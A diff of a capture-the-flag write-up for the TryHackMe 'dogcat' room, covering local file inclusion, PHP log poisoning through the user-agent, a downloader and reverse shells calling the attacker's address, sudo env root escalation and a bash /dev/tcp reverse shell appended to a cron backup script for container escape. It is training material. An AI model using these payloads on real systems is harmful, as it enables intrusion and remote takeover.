@@ -11,6 +11,8 @@ tags:
 
 These notes are from a challenge I did @[tryhackme](https://tryhackme.com) called [dogcat](https://tryhackme.com/room/dogcat).
 
+The addresses and tool output below are from the original room session. Substitute your current target and VPN addresses when repeating the commands.
+
 ## First look
 
 We know there is a website hosting dog and cat pictures. Let's have a look...
@@ -46,15 +48,15 @@ gobuster dir -w /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt -u 
 
 Gobuster reveals the following three folders:
 
-``` sh
+``` txt
 /cats                 (Status: 301) [Size: 311] [→ http://10.10.46.238/cats/]
 /dogs                 (Status: 301) [Size: 311] [→ http://10.10.46.238/dogs/]
 /server-status        (Status: 403) [Size: 277]
 ```
 
-So basically we have a folder /dog with random dog pics and a folder /cat with random cat pics.
+So basically we have `/dogs` and `/cats` directories with pictures.
 
-Opening [/server-status](http://httpd.apache.org/docs/2.4/mod/mod_status.html) we get the error so probably with a .htaccess file.
+Opening [/server-status](https://httpd.apache.org/docs/2.4/mod/mod_status.html) returns 403. Access is restricted, but this response alone does not tell us whether the restriction comes from `.htaccess` or the main Apache configuration.
 
 ``` txt
 Forbidden
@@ -67,7 +69,7 @@ Apache/2.4.38 (Debian)
 
 Running nikto confirms the apache web server and shows PHP is used: ```nikto -h 10.10.46.238```
 
-``` sh
+``` txt
 nikto -h 10.10.46.238
 - Nikto v2.1.6
 ---------------------------------------------------------------------------
@@ -92,7 +94,7 @@ nikto -h 10.10.46.238
 
 ## Visit website
 
-So now we know machine 10.10.46.238 is running a Debian based Apache (2.4.38 ) web server with PHP (7.4.3) serving a website with dogs and cats (probably stored under "/dogs" and "/cats").
+The HTTP service advertises Apache 2.4.38 with Debian packaging and PHP 7.4.3. This does not establish the host OS: SSH advertises Ubuntu packaging, and the web service turns out to run in a container.
 
 Let's visit the page on port 80 and click on dog or cat:
 
@@ -117,7 +119,7 @@ Warning: include(): Failed opening 'somethingwithdog.php' for inclusion (include
 
 So we know the page requires us to include dog (or cat) in the view-parameter of the request and then includes a file with whatever is in the view-parameter followed by ".php". But the file does not have to be in the same directory as the programmer had intended, maybe we can try to add a relative path to the file name.
 
-We know the website is served using apache 2.4.38 (from opening /server-status and running nmap) so we could have a look at well known apache files e.g. the log files. Just to be safe, fell free to add as many ../ as you want :D
+We know the website is served using Apache, so we could look at common Apache files such as its logs. Add enough `../` components to reach the filesystem root :D
 
 ``` html
 ?view=./cat/../../../../../../../../var/log/apache2/access.log
@@ -125,12 +127,12 @@ We know the website is served using apache 2.4.38 (from opening /server-status a
 
 This fails with the same error as above. So it seems we can only view ".php" files...
 
-### Log Poisoning
+### Reading PHP source
 
 Based on how we can manipulate the view parameter, this page may be vulnerable to [Local File Inclusion](https://blog.sqreen.com/local-file-inclusions-explained/).
 
 With 'php://filter/convert.base64-encode/resource=' we can convert the given resource to base64
-With './cat/../index' we add they keyword cat and move back to the main web folder and choose index.php
+With './cat/../index' we include the required keyword `cat`, move back to the main web folder and choose index.php. The application appends `.php`.
 
 ``` html
 ?view=php://filter/convert.base64-encode/resource=./cat/../index
@@ -176,7 +178,7 @@ The index.php looks as follows:
 </html>
 ```
 
-The interesting line here is```$ext = isset($_GET["ext"]) ? $_GET["ext"] : '.php';```. We see that if we add the parameter```?ext``` we are no longer limited to requesting php files. We can add e.g.```&ext=.txt``` or```&ext=.log``` to view a text or log file or simply keep the parameter empty to view any file```&ext=```.
+The interesting line here is `$ext = isset($_GET["ext"]) ? $_GET["ext"] : '.php';`. Because `view` is already a query parameter, append `&ext=.txt` or `&ext=.log` to change the suffix, or `&ext=` to append nothing. This works because this particular source accepts an empty `ext` value; it is not a general PHP inclusion bypass.
 
 Now lets try looking at the apache2 access.log files again (this time with the "ext" parameter):
 
@@ -194,13 +196,15 @@ If you feel lucky, you could've guessed that there is a flag.php in the main fol
 
 We get the message: ```Here you go!PD9waHAKJGZsYWdfMSA9ICJUSE17VGgxc18xc19OMHRfNF9DYXRkb2d...```
 
-Which we can decode as follows to get the first flag:
+The following shortened example decodes only a prefix, not the complete flag. To recover the flag, decode the complete Base64 response after `Here you go!`, without the ellipsis:
 
 ``` sh
 echo "PD9waHAKJGZsYWdfMSA9ICJUSE17VGgxc18xc19OMHRfNF9DYXRkb2d=" | base64 --decode
 ```
 
 However, this was a lucky guess... maybe there is another way to get there...
+
+### Log poisoning
 
 We can try to inject PHP code to the access.log and trigger the code by visiting the page. Remember from above, there are two things we can manipulate at request time that are written to the logs, the URL request including parameters and the user-agent. Let's try running a request e.g.:
 
@@ -211,7 +215,7 @@ We can try to inject PHP code to the access.log and trigger the code by visiting
 Unfortunantly this fails as e.g. all spaces are URL encoded. However, there are clear spaces visible in the user-agent. Let's try to change the user-agent string:
 
 ``` sh
-curl -A "<?php echo "HI!";?>" http://10.10.46.238
+curl -A '<?php echo "HI!"; ?>' http://10.10.46.238
 ```
 
 Success! The user-agent string can be used to inject PHP code. Let's use this to download a php reverse shell.
@@ -220,7 +224,11 @@ Success! The user-agent string can be used to inject PHP code. Let's use this to
 
 Kali comes with some reverse shells e.g. [php-reverse-shell](http://pentestmonkey.net/tools/php-reverse-shell) "/usr/share/webshells/php/php-reverse-shell.php".
 
-Let's create a copy of this file and modify the two input fields marked with "// CHANGE THIS". The IP address to put here belongs to our kali machine.
+Copy it to `shell.php` in the directory you will serve, then modify the two fields marked with "// CHANGE THIS". The IP address belongs to our Kali machine.
+
+``` sh
+cp /usr/share/webshells/php/php-reverse-shell.php shell.php
+```
 
 ```config
 $ip = '10.9.182.239';  // CHANGE THIS
@@ -229,8 +237,8 @@ $port = 9999;          // CHANGE THIS
 
 Serve the file e.g. with python as follows:
 
-``` py
-python -m http.server 9090
+``` sh
+python3 -m http.server 9090
 ```
 
 And start netcat on port 9999 in a second shell:
@@ -249,7 +257,14 @@ Alternatively we could use any other tool to send a GET request with custom user
 
 ``` py
 import requests
-print (requests.get('http://10.10.46.238/?view=cat', headers={'User-Agent': '<?php file_put_contents("shell.php",file_get_contents("http://10.9.182.239:9090/shell.php")); ?>',}).text)
+
+response = requests.get(
+    'http://10.10.46.238/?view=cat',
+    headers={'User-Agent': '<?php file_put_contents("shell.php",file_get_contents("http://10.9.182.239:9090/shell.php")); ?>'},
+    timeout=10,
+)
+response.raise_for_status()
+print(response.text)
 ```
 
 Use the previous technique to include the access log again:
@@ -258,7 +273,7 @@ Use the previous technique to include the access log again:
 ?view=./cat/../../../../../../../../var/log/apache2/access&ext=.log
 ```
 
-You should not see our injected agent string because the injected php code is interpreted and executed and has no output. But you can see if this worked by checking the status of the python HTTP server.
+Including the log interprets the injected PHP. The downloader has no success output, so silence alone proves nothing: check the Python server for a successful GET of `/shell.php` and verify that the destination file was written.
 
 We can now start the shell.php located in the the main web folder:
 
@@ -271,6 +286,11 @@ Running```whoami``` we see we are user "www-data". Searching for flag2 reveals t
 
 ``` sh
 find / -type f -iname "flag*"
+```
+
+Recorded results:
+
+``` txt
 var/www/html/flag.php
 var/www/flag2_QMW7JvaY2LvK.txt
 ```
@@ -286,12 +306,17 @@ Btw, it is possible to view flag2 within the browser and without reverse shell:
 Now that we have a shell as user "www-data":
 
 - let's see what this user is allowed to do: ```sudo -l```
-- We can [exploit the env privilege](https://gtfobins.github.io/) with this command to gain root access: ```sudo /usr/bin/env sudo -i```
+- If `sudo -l` permits running `/usr/bin/env` as root without restricting its arguments, we can [use that permission](https://gtfobins.github.io/) to start a root shell: `sudo /usr/bin/env /bin/sh`.
 
 Running```whoami``` we can see that we are root. Now, let's again look for a flag:
 
 ``` sh
 find / -type f -iname "flag*"
+```
+
+Recorded result:
+
+``` txt
 /root/flag3.txt
 ```
 
@@ -307,28 +332,33 @@ The hostname looks like a default docker container name.
 - Let's see if proc/self/cgroup contains "docker" or "lxc": ```grep 'docker\|lxc' /proc/1/cgroup```.
 - or run this script: ```echo IsContainer: ; if [[ -f /.dockerenv ]] || grep -Eq '(lxc|docker)' /proc/1/cgroup; then echo True; else echo False; fi```
 
-So we know we are running in a container. Let us look around and find other interesting files e.g.:
+These are container clues, not a definitive test. In particular, cgroup v2 may not include `docker` in this file. Let us look around and find other interesting files:
 
-- search for largest files: ```lsof / | awk '{ if($7 > 1048576) print $7/1048576 "MB" " " $9 " " $1 }' | sort -n -u | tail```
-- or search for newest files```find / -type d \( -name sys -o -name proc \) -prune -o -name "*"  -mtime -0.02 -print```
+- Inspect large open files: `lsof / | awk '{ if($7 > 1048576) print $7/1048576 "MB" " " $9 " " $1 }' | sort -n -u | tail`. This is not an inventory of all files.
+- Find files modified within the last 30 minutes: `find / \( -path /sys -o -path /proc -o -path /dev \) -prune -o -type f -mmin -30 -print`.
 
 We find that "backup.tar" was last updated and it is updated every minute!
 It seems as if the backup is created using the shell script in the same folder.
 
-This looks promising: We are root in a container that hosts the dogcat website and there is a script triggered from outside of the container running the "backup.sh" script (that we are able to edit) every minute.
+This looks promising: we are root in the web container and can edit `backup.sh`. The regular updates suggest a scheduled job; they do not by themselves prove that the job runs on the host.
 
 Let's try to exploit the backup.sh with a bash reverse shell:
 
 - Start a new netcat session on your system: ```nc -lvnp 7777```
-- Append the bash reverse shell to the backup script: ```echo "bash -i >& /dev/tcp/10.9.182.239/7777 0>&1" >> backup.sh```
+- From the backup directory, append a command that explicitly lets Bash parse its redirections: `printf '%s\n' "bash -c 'bash -i >& /dev/tcp/10.9.182.239/7777 0>&1'" >> backup.sh`.
 
-After waiting at most 59 seconds the backup job will trigger, run our modified script and we get another shell from the container host system.
+In the recorded session, the next backup run produced another shell. Timing depends on the scheduler and job duration, so there is no guaranteed 59-second limit.
 
-Running```whoami``` we can see that we are root - whoop whoop!
+Running `whoami` shows root - whoop whoop! That alone does not prove an escape, since we were already root in the container. Compare the hostname, filesystem and container markers with the earlier shell to establish that this is the host context.
 
 Let's search for flag 4:
 
 ``` sh
 find / -type f -iname "flag*"
+```
+
+Recorded result:
+
+``` txt
 container/flag4.txt
 ```
